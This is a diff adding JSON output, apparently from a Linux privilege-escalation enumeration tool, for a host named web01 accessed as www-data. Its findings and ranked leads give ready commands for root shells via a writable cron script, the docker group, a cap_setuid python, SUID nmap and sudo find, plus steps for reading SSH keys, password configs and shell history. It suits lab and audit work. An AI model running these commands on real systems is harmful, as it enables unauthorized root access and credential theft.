@@ -1,0 +1,340 @@
+{
+  "version": "0.3.4",
+  "facts": {
+    "meta": {
+      "user": "www-data",
+      "id": "uid=33(www-data) gid=33(www-data) groups=33(www-data),999(docker)",
+      "hostname": "web01",
+      "uname": "Linux web01 5.13.0-30-generic #33-Ubuntu SMP x86_64 GNU/Linux",
+      "kernel": "5.13.0-30-generic",
+      "os": "Ubuntu 20.04.3 LTS",
+      "path": "/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+      "shell": "/usr/sbin/nologin",
+      "sudo_version": "Sudo version 1.8.31"
+    },
+    "groups": [
+      "www-data",
+      "docker"
+    ],
+    "is_root": false
+  },
+  "findings": [
+    {
+      "module": "sudo",
+      "port": 0,
+      "title": "sudo: NOPASSWD find",
+      "severity": "high",
+      "detail": "You can run `/usr/bin/find` via sudo, and it has a known shell escape. find ... -exec /bin/sh runs as the owner",
+      "data": {
+        "url": "https://gtfobins.github.io/gtfobins/find/"
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "sudo",
+      "port": 0,
+      "title": "sudo: NOPASSWD systemctl (fixed arguments)",
+      "severity": "medium",
+      "detail": "You can run `/usr/bin/systemctl` via sudo, but the arguments are fixed, so the usual systemctl shell escape doesn't directly apply. Look for a $PATH hijack, a config/file it reads that you control, or a wildcard.",
+      "data": {
+        "url": "https://gtfobins.github.io/gtfobins/systemctl/"
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "suid",
+      "port": 0,
+      "title": "SUID: nmap",
+      "severity": "high",
+      "detail": "`/usr/bin/nmap` is SUID-root and has a known shell escape. old nmap has --interactive",
+      "data": {
+        "url": "https://gtfobins.github.io/gtfobins/nmap/"
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "suid",
+      "port": 0,
+      "title": "pkexec is SUID (PwnKit)",
+      "severity": "medium",
+      "detail": "pkexec is present and SUID. Unpatched polkit is vulnerable to CVE-2021-4034 (PwnKit), a reliable local root. Confirm the polkit version before relying on it.",
+      "data": {
+        "url": "https://github.com/ly4k/PwnKit"
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "suid",
+      "port": 0,
+      "title": "Unusual SUID binaries",
+      "severity": "low",
+      "detail": "These SUID-root files aren't standard. A custom or old one may be the intended route - check versions and what each one does.",
+      "data": {
+        "lines": [
+          "/opt/backup/backup-suid"
+        ]
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "caps",
+      "port": 0,
+      "title": "Capability: python3.8 has cap_setuid",
+      "severity": "medium",
+      "detail": "`/usr/bin/python3.8 cap_setuid+ep` - cap_setuid lets this binary set its UID to 0. On a scripting binary (python, perl, ruby) that's a direct root shell.",
+      "data": {},
+      "protocol": "tcp"
+    },
+    {
+      "module": "cron",
+      "port": 0,
+      "title": "Writable cron script: /opt/scripts/cleanup.sh",
+      "severity": "high",
+      "detail": "`/opt/scripts/cleanup.sh` runs from cron (often as root) and you can write to it. Append a reverse shell or a SUID-bash line and wait for the next run.",
+      "data": {},
+      "protocol": "tcp"
+    },
+    {
+      "module": "cron",
+      "port": 0,
+      "title": "Root crontab",
+      "severity": "info",
+      "detail": "Scheduled jobs. Look for scripts in writable paths, wildcards (tar/rsync injection), or a PATH set to somewhere you can write.",
+      "data": {
+        "lines": [
+          "# m h dom mon dow user  command",
+          "*/5 *   * * *   root    /opt/scripts/cleanup.sh"
+        ]
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "nfs",
+      "port": 0,
+      "title": "NFS export with no_root_squash",
+      "severity": "high",
+      "detail": "`/srv/share 10.10.0.0/16(rw,sync,no_root_squash)` - mount it from a box where you're root, drop a SUID binary in it, and run that SUID binary here.",
+      "data": {
+        "url": "https://gtfobins.github.io/"
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "groups",
+      "port": 0,
+      "title": "Member of the 'docker' group",
+      "severity": "high",
+      "detail": "Members of the docker group can mount the host filesystem as root inside a container.",
+      "data": {},
+      "protocol": "tcp"
+    },
+    {
+      "module": "creds",
+      "port": 0,
+      "title": "Readable SSH private keys",
+      "severity": "medium",
+      "detail": "Private keys you can read. Try each against this host and others as its owner.",
+      "data": {
+        "lines": [
+          "/home/dev/.ssh/id_rsa"
+        ]
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "creds",
+      "port": 0,
+      "title": "Config files mentioning a password",
+      "severity": "medium",
+      "detail": "Readable files that contain 'password'. Reused passwords are the most common privesc on easy boxes - check each, then try `su` to other users.",
+      "data": {
+        "lines": [
+          "/var/www/html/config.php",
+          "/var/www/html/wp-config.php"
+        ]
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "creds",
+      "port": 0,
+      "title": "Readable shell history",
+      "severity": "low",
+      "detail": "History files can hold passwords typed on the command line.",
+      "data": {
+        "lines": [
+          "/home/dev/.bash_history"
+        ]
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "system",
+      "port": 0,
+      "title": "sudo may be vulnerable to Baron Samedit (CVE-2021-3156)",
+      "severity": "medium",
+      "detail": "Reported sudo version: Sudo version 1.8.31. Versions 1.8.2-1.9.5p1 are affected by a heap overflow that gives root. Many distros backported a fix, so confirm before relying on it.",
+      "data": {
+        "url": "https://github.com/blasty/CVE-2021-3156"
+      },
+      "protocol": "tcp"
+    },
+    {
+      "module": "system",
+      "port": 0,
+      "title": "Kernel in the Dirty Pipe range (CVE-2022-0847)",
+      "severity": "low",
+      "detail": "Kernel 5.13.0-30-generic. 5.8 through 5.16.11 are affected by Dirty Pipe. Confirm the exact patch level - distros fixed it in point releases.",
+      "data": {},
+      "protocol": "tcp"
+    },
+    {
+      "module": "system",
+      "port": 0,
+      "title": "3 process(es) running as root (snapshot)",
+      "severity": "info",
+      "detail": "A single snapshot of root processes. Something custom here may be a cron/timer job you can't see directly - worth watching with pspy.",
+      "data": {
+        "lines": [
+          "root       1 /sbin/init",
+          "root     812 /usr/sbin/apache2 -k start",
+          "root     940 /opt/scripts/watcher"
+        ]
+      },
+      "protocol": "tcp"
+    }
+  ],
+  "leads": [
+    {
+      "kind": "sudo-gtfo",
+      "port": 0,
+      "title": "sudo find -> root shell",
+      "why": "/usr/bin/find can run other commands, so sudo makes it a root shell. See https://gtfobins.github.io/gtfobins/find/",
+      "command": "sudo /usr/bin/find",
+      "score": 96,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "cron-writable",
+      "port": 0,
+      "title": "Edit /opt/scripts/cleanup.sh (runs from cron)",
+      "why": "A script a root cron job runs is writable by you; what you add runs as root.",
+      "command": "echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> /opt/scripts/cleanup.sh",
+      "score": 94,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "docker-group",
+      "port": 0,
+      "title": "Abuse the docker group",
+      "why": "Members of the docker group can mount the host filesystem as root inside a container.",
+      "command": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh",
+      "score": 93,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "caps-setuid",
+      "port": 0,
+      "title": "python3.8 has cap_setuid -> root",
+      "why": "/usr/bin/python3.8 can set its UID to 0 via file capabilities.",
+      "command": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+      "score": 90,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "suid-gtfo",
+      "port": 0,
+      "title": "SUID nmap -> root shell",
+      "why": "/usr/bin/nmap runs as root because it's SUID, and it can spawn a shell. See https://gtfobins.github.io/gtfobins/nmap/",
+      "command": "/usr/bin/nmap  # see GTFOBins for the exact SUID invocation",
+      "score": 88,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "nfs-norootsquash",
+      "port": 0,
+      "title": "Mount /srv/share and plant a SUID binary",
+      "why": "no_root_squash means root on the client is root on the share.",
+      "command": "# on your box:  mount -t nfs web01:/srv/share /mnt",
+      "score": 82,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "pwnkit",
+      "port": 0,
+      "title": "PwnKit (CVE-2021-4034) via pkexec",
+      "why": "pkexec is SUID; unpatched polkit gives instant root. Check the version first.",
+      "command": "pkexec --version",
+      "score": 78,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "sudo-baron-samedit",
+      "port": 0,
+      "title": "Check sudo for Baron Samedit (CVE-2021-3156)",
+      "why": "The sudo version is in the vulnerable range; confirm with the check, then exploit.",
+      "command": "sudoedit -s / 2>&1 | head  # a 'malloc' crash means likely vulnerable",
+      "score": 76,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "sudo-other",
+      "port": 0,
+      "title": "sudo systemctl (args fixed) - look closer",
+      "why": "sudo lets you run /usr/bin/systemctl with fixed args; check for a PATH hijack or a file it reads that you can write.",
+      "command": "sudo /usr/bin/systemctl",
+      "score": 70,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "ssh-key",
+      "port": 0,
+      "title": "Reuse a readable SSH private key",
+      "why": "A private key readable by you may log in as its owner here or elsewhere.",
+      "command": "chmod 600 key; ssh -i key <user>@web01",
+      "score": 60,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "creds-config",
+      "port": 0,
+      "title": "Read configs for a reusable password",
+      "why": "Config files you can read mention a password; people reuse them for su/ssh.",
+      "command": "grep -ri password /var/www/html 2>/dev/null",
+      "score": 52,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "suid-unknown",
+      "port": 0,
+      "title": "Look at SUID backup-suid",
+      "why": "/opt/backup/backup-suid is SUID-root and not a standard binary; check its version and behaviour.",
+      "command": "ls -la /opt/backup/backup-suid",
+      "score": 48,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "history",
+      "port": 0,
+      "title": "Grep shell history for secrets",
+      "why": "Readable history may hold a password typed as an argument.",
+      "command": "cat /home/dev/.bash_history",
+      "score": 44,
+      "protocol": "tcp"
+    },
+    {
+      "kind": "kernel-dirtypipe",
+      "port": 0,
+      "title": "Check the kernel for Dirty Pipe (CVE-2022-0847)",
+      "why": "Kernel 5.13.0-30-generic is in the Dirty Pipe range; confirm the exact build before exploiting.",
+      "command": "uname -r",
+      "score": 38,
+      "protocol": "tcp"
+    }
+  ],
+  "checked_clean": [
+    "SGID binaries",
+    "critical file permissions",
+    "writable systemd units"
+  ]
+}
